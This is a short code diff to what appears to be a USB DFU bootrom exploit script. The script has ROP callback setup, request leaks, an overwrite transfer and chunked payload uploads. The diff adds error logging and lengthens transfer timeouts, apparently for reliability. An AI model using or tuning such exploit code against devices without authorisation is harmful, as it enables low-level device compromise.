@@ -51,7 +51,8 @@ def libusb1_async_ctrl_transfer(device, bmRequestType, bRequest, wValue, wIndex,
 def libusb1_no_error_ctrl_transfer(device, bmRequestType, bRequest, wValue, wIndex, data_or_wLength, timeout):
   try:
     device.ctrl_transfer(bmRequestType, bRequest, wValue, wIndex, data_or_wLength, timeout)
-  except usb.core.USBError:
+  except usb.core.USBError as e:
+    log_ts('USB transfer raised %s (backend_error_code=%s): %s' % (type(e).__name__, getattr(e, 'backend_error_code', 'unknown'), str(e)))
     pass
 
 def usb_rop_callbacks(address, func_gadget, callbacks):
@@ -505,10 +506,10 @@ def exploit():
   else:
     for i in range(config.leak):
       usb_req_leak(device)
-  ret_ow = libusb1_no_error_ctrl_transfer(device, 0, 0, 0, 0, config.overwrite, 100)
+  ret_ow = libusb1_no_error_ctrl_transfer(device, 0, 0, 0, 0, config.overwrite, 1000)
   log_ts('Overwrite transfer (%d bytes) result: %s' % (len(config.overwrite), str(ret_ow)))
   for i in range(0, len(payload), 0x800):
-    ret_pl = libusb1_no_error_ctrl_transfer(device, 0x21, 1, 0, 0, payload[i:i+0x800], 100)
+    ret_pl = libusb1_no_error_ctrl_transfer(device, 0x21, 1, 0, 0, payload[i:i+0x800], 1000)
     log_ts('Payload upload chunk (%d bytes) result: %s' % (min(0x800, len(payload)-i), str(ret_pl)))
   log_ts('Stage 5/6: Final USB reset and reopening DFU handle...')
   dfu.usb_reset(device)
